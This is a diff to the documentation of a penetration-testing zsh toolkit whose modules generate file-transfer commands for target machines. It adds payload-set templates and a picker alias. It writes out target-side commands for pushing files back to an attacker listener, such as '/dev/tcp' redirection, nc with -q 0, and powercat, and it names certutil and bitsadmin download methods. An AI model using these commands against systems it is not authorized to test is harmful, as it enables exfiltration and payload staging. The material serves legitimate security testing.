@@ -70,7 +70,15 @@ contains it (case-insensitive). One candidate is returned directly in `REPLY`
 (no TUI); several open an fzf picker over exactly those candidates; zero
 (keyword case) returns 2 with a stderr diagnostic. Cancel or missing fzf
 returns 1. The selected label is also set in `II_PICK_METHOD_LABEL`. Both
-bundled modules use it behind their `--pic` flag (see below).
+bundled modules use it behind their `--pic`/`-pc` flag (see below).
+
+Two more shared helpers back the module payload sets. `ii_pick_set_load
+<set_root> <scan_rel> [strip_rel]` lists regular files under
+`<set_root>/<scan_rel>` (sorted) and fills `II_PICK_SET_ENTRIES` with
+`LABEL<TAB>TEMPLATE`, where TEMPLATE is the file's first line and LABEL is the
+file path relative to `<set_root>` with `strip_rel` removed. `ii_pick_render
+<template>` replaces every `${name}` token from the `II_PICK_VARS` associative
+array (unknown tokens stay verbatim) and returns the result in `REPLY`.
 
 ## fast-http-cmdgen
 
@@ -79,18 +87,30 @@ prints the target-side download command; `download` runs `uploadserver` on Kali
 and prints the target-side upload command so the target pushes a file back.
 
 ```text
-ii m fast-http-cmdgen upload   --shell (cmd|powershell|bash) [--lfile PATH] [--rdir DIR] [--lport N] [--pic [KEYWORD]]
-ii m fast-http-cmdgen download --shell (cmd|powershell|bash) [--rfile PATH] [--ldir DIR] [--lport N] [--pic [KEYWORD]]
+ii m fast-http-cmdgen upload   --shell (cmd|powershell|bash) [--lfile PATH] [--rdir DIR] [--lport N] [--pic|-pc [KEYWORD]]
+ii m fast-http-cmdgen download --shell (cmd|powershell|bash) [--rfile PATH] [--ldir DIR] [--lport N] [--pic|-pc [KEYWORD]]
 ```
 
 `--shell` selects the target shell and is required. It chooses the printed
 command block, the default `rdir`, and the path-joining style:
 
-| Shell | Printed commands | Default rdir | RFILE join |
+| Shell | Printed commands (payload-set labels) | Default rdir | RFILE join |
 | --- | --- | --- | --- |
-| `cmd` | certutil, bitsadmin, iwr (via powershell.exe), wget.exe, curl.exe | `%TEMP%` | backslash |
-| `powershell` | Invoke-WebRequest, curl.exe | `$env:temp` | backslash, PS-expanding double quotes |
-| `bash` | wget, curl | `/tmp` | forward slash |
+| `cmd` | `win/cmd/certutil`, `win/cmd/bitsadmin`, `win/cmd/powershell-iwr`, `win/cmd/wget`, `win/cmd/curl` | `%TEMP%` | backslash |
+| `powershell` | `win/powershell/iwr`, `win/powershell/curl` | `$env:temp` | backslash, PS-expanding double quotes |
+| `bash` | `lin/bash/wget`, `lin/bash/curl` | `/tmp` | forward slash |
+
+### Payload set
+
+The transfer methods are not hardcoded in the module; they live in a payload
+set directory next to the module file:
+`<module dir>/fast-http-cmdgen/payloads/<dir>/<os>/<shell>/<method>` (override
+the root with `II_FHC_SET_DIR`). Each file is one command template whose first
+line uses `${url}` and `${file}` tokens, rendered per invocation. The label
+shown in the picker and used for keyword matching is the path relative to the
+direction segment — e.g. `win/cmd/powershell-iwr` means "run iwr through
+`powershell.exe -NoProfile -Command` from a cmd shell". Adding or editing a
+method is a file edit; no module code change is needed.
 
 Variable resolution for `lfile`, `rdir`, and `lport` is explicit flag first,
 then the lowercase shell variable, then the live tmux `ii_` value. `lhost`
@@ -136,16 +156,19 @@ On the Kali command line, quote Windows `rfile` values that contain backslashes
 (e.g. `--rfile '%TEMP%\x.exe'`) so the shell does not consume them; an unquoted
 backslash path can lose its separator and be misread as a bare filename.
 
-### --pic
+### --pic / -pc
 
-`--pic [KEYWORD]` selects one transfer method from the per-shell catalog above
-and copies just that target command to the clipboard (via `ii_zsh_clip_copy`)
-instead of printing the whole block; the local server still starts afterward.
-With no keyword and a single-method shell (e.g. download) it copies directly;
-with several methods it opens the fzf picker over them. A keyword narrows to the
-matching labels: one match copies directly, several open the picker over that
-subset, none errors with status 2. The copied text is only the target-side
-command — the thing to run on the target — never the Kali server line.
+`--pic [KEYWORD]` (alias `-pc`) selects one transfer method from the payload
+set above and copies just that target command to the clipboard (via
+`ii_zsh_clip_copy`) instead of printing the whole block; the local server still
+starts afterward. With no keyword and a single-method shell (e.g. download) it
+copies directly; with several methods it opens the fzf picker over them. A
+keyword narrows to the labels that contain it as a substring, so path segments
+work too: `iwr` matches both `win/powershell/iwr` and `win/cmd/powershell-iwr`
+(picker), while `powershell-iwr` or `cmd/certutil` pin one entry (direct copy).
+One match copies directly, several open the picker over that subset, none
+errors with status 2. The copied text is only the target-side command — the
+thing to run on the target — never the Kali server line.
 
 Sources: [fast-http-cmdgen module](../src/module/fast-http-cmdgen.zsh),
 [contract](../test/contract/fast-http-cmdgen).
@@ -159,24 +182,31 @@ target-side send commands and receives into `$PWD/ii-loot`. Without `--pic` all
 of a shell's methods print; with `--pic` one is chosen and copied.
 
 ```text
-ii m fast-nc-cmdgen upload   --shell (cmd|powershell|bash) [--nc-path PATH] [--lfile P] [--rdir D] [--lport N] [--pic [KEYWORD]] [--connect]
-ii m fast-nc-cmdgen download --shell (cmd|powershell|bash) [--nc-path PATH] [--rfile P] [--ldir D] [--lport N] [--pic [KEYWORD]] [--connect]
+ii m fast-nc-cmdgen upload   --shell (cmd|powershell|bash) [--nc-path PATH] [--lfile P] [--rdir D] [--lport N] [--pic|-pc [KEYWORD]] [--connect]
+ii m fast-nc-cmdgen download --shell (cmd|powershell|bash) [--nc-path PATH] [--rfile P] [--ldir D] [--lport N] [--pic|-pc [KEYWORD]] [--connect]
 ```
 
 `--nc-path` is the nc location **on the target** (flag first, then the lowercase
 shell variable `nc_path`, then the live tmux `ii_` value). It is optional: when
 unset it defaults to `nc.exe` for `cmd`/`powershell` and `nc` for `bash`. Only
-the `nc` and `power` methods reference it; `powercat`, `devtcp`, and `busybox`
-use their own binary. The Kali-side backend always uses `nc` from PATH.
+the `nc` and `powershell-nc` methods reference it (as `${ncbin}`); `powercat`,
+`dev-tcp`, and `busybox` use their own binary. The Kali-side backend always uses
+`nc` from PATH.
 
-Each shell offers several transfer methods (the `--pic` catalog). In the default
-Kali-listens mode (`kl`) the target connects:
+Like fast-http-cmdgen, the methods come from a payload set next to the module
+file: `<module dir>/fast-nc-cmdgen/payloads/<dir>/<mode>/<os>/<shell>/<method>`
+(override with `II_FNC_SET_DIR`). Templates use `${ncbin}`, `${lhost}`,
+`${port}`, and `${file}` tokens. In the default Kali-listens mode (`kl`) the
+target connects:
 
 | Shell | Methods (label) | Target command (upload / download) |
 | --- | --- | --- |
-| `cmd` | `nc`, `power` | `<nc> LHOST PORT > rdir\file` / `<nc> -q 0 LHOST PORT < rfile`; `power` wraps the same in `powershell.exe -NoProfile -Command "..."` |
-| `powershell` | `nc`, `powercat` | `cmd /c "<nc> ..."` (PS 5.1 `>` is UTF-16LE and `<` unsupported) / `powercat.exe -c LHOST -p PORT -o\|-i rfile` |
-| `bash` | `nc`, `devtcp`, `busybox` | `<nc> ... > rdir/file`; `devtcp` = `cat > rfile < /dev/tcp/LHOST/PORT`; `busybox` = `busybox nc ...` |
+| `cmd` | `win/cmd/nc`, `win/cmd/powershell-nc` | `<nc> LHOST PORT > rdir\file` / `<nc> -q 0 LHOST PORT < rfile`; `powershell-nc` wraps the same in `powershell.exe -NoProfile -Command "..."` |
+| `powershell` | `win/powershell/nc`, `win/powershell/powercat` | `cmd /c "<nc> ..."` (PS 5.1 `>` is UTF-16LE and `<` unsupported) / `powercat.exe -c LHOST -p PORT -o\|-i rfile` |
+| `bash` | `lin/bash/nc`, `lin/bash/dev-tcp`, `lin/bash/busybox` | `<nc> ... > rdir/file`; `dev-tcp` = `cat > rfile < /dev/tcp/LHOST/PORT`; `busybox` = `busybox nc ...` |
+
+In target-listens mode (`tl`) the listen command is shell-agnostic, so its
+entries live under the `any` shell segment: `<os>/any/nc` and `<os>/any/busybox`.
 
 The download target command carries `-q 0` because traditional nc does not
 half-close on stdin EOF: without it the sender (and therefore the Kali
@@ -208,12 +238,15 @@ Download lands in `$PWD/ii-loot` (created if missing), overridable with
 so the module applies the same `(N)` auto-rename scheme itself: an existing
 `report.exe` yields `report (1).exe`, then `report (2).exe`, and so on.
 
-### --pic
+### --pic / -pc
 
-Same selection model as fast-http-cmdgen: pick one method from the per-shell
-catalog above, copy just that target command to the clipboard, then start the
-Kali backend. One match copies directly; several open the fzf picker over the
-matched subset (or the full catalog with no keyword); none errors with status 2.
+Same selection model as fast-http-cmdgen: `--pic [KEYWORD]` (alias `-pc`) picks
+one method from the payload set above, copies just that target command to the
+clipboard, then starts the Kali backend. Keywords match the path labels, so a
+bare `nc` matches both `win/cmd/nc` and `win/cmd/powershell-nc` (picker), while
+`powershell-nc`, `dev-tcp`, or `cmd/nc` pin one entry (direct copy). One match
+copies directly; several open the fzf picker over the matched subset (or the
+full catalog with no keyword); none errors with status 2.
 
 ### --connect (TLKC)
 
@@ -241,6 +274,8 @@ Sources: [fast-nc-cmdgen module](../src/module/fast-nc-cmdgen.zsh),
 | --- | --- |
 | `II_MODULE_DIR` | `${II_ROOT}/module`; set before sourcing to use another root. The root is replaced, not merged with the bundled directory. |
 | `II_PICK_STATE_DIR` | `$HOME/.config/ii/module`; state root for the shared picker (per-module `bins.tsv` under `<dir>/<namespace>/`). Test hook. |
+| `II_FHC_SET_DIR` | `<module dir>/fast-http-cmdgen/payloads`; alternate payload-set root for fast-http-cmdgen. |
+| `II_FNC_SET_DIR` | `<module dir>/fast-nc-cmdgen/payloads`; alternate payload-set root for fast-nc-cmdgen. |
 
 Sources: [module framework](../src/zsh/lib/ordinary_module.zsh),
 [shared picker](../src/zsh/lib/ordinary_pick.zsh),
